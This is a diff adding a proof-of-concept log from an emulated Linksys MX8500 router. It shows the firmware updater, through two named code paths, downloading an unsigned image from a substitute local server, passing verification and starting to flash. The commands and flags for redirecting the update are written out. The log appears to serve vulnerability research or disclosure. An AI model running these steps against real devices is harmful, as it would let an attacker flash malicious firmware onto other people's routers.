@@ -1,0 +1,29 @@
+$ qemu-system-arm -M virt,highmem=off -cpu cortex-a15 -accel tcg -m 900 -smp 4 -kernel vmlinuz-6.1.0-50-armmp
+[POC] HEAD /FW_MX8500_1.0.11.208938_prod.img -> HTTP/1.1 200 OK Content-Length: 64356352
+[POC] GET /api/v2/fw/update -> {"version": "1.0.11.208938", "release_date": "2026-12-29", "download_url": "http://127.
++++POC B2 mesh-child form update_slave:176: fwupd -m 2 -U http://127.0.0.1:8090/cache/FW_MX8500_1.0.11.208938_prod.img
+[POC] fwupd -U exit code = 0
+* Could not resolve: update1.linksys.com (Could not contact DNS servers)
+[fwupd] status details:"ERROR: Connecting server"
++++POC B3 alternate-server form service_autofwup.sh:121: fwupd -m 2 -u http://127.0.0.1:8090 -d+++
+[fwupd]    ServerURI: http://127.0.0.1:8090
+[fwupd] version:1.0.11.208938
+[fwupd] download_url:http://127.0.0.1:8090/FW_MX8500_1.0.11.208938_prod.img
+[fwupd] signed: false
+[fwupd] filename:_1.img, version:1.0.11.208938, license:N, set_download:Y
+[fwupd] fullpath: /tmp/var/config/downloads/_1.img
+[fwupd] Downloading..
+[fwupd] 64356352 / 64356352
+[fw.sh] verify_linksys_header: success
+[fwupd] Image verification succeeded (1)
+[fwupd] name=_1.img, ext=, partition=/dev/mmcblk0p16, version=1.0.11.208938
+[fwupd] Flashing..
+[fwupd] Image: /tmp/var/config/downloads/_1.img
+[fwupd] QuitHandler: sig = 15
+[POC] fwupd -u exit code = 0
+    > GET /api/v2/fw/update?mac_address=&model_number=&hardware_version=1&installed_version=1.0.11.208937&serial_numbe
+    < HTTP/1.1 200 OK
+    < Content-Length: 264
+$ GET /   -> HTTP/1.1 200 OK
+$ GET /fwupdate.html   -> HTTP/1.1 401 Unauthorized
+$ POST /JNAP/   -> { "result": "_ErrorUnauthorized", "error": "Invalid authorization credentials ''" }
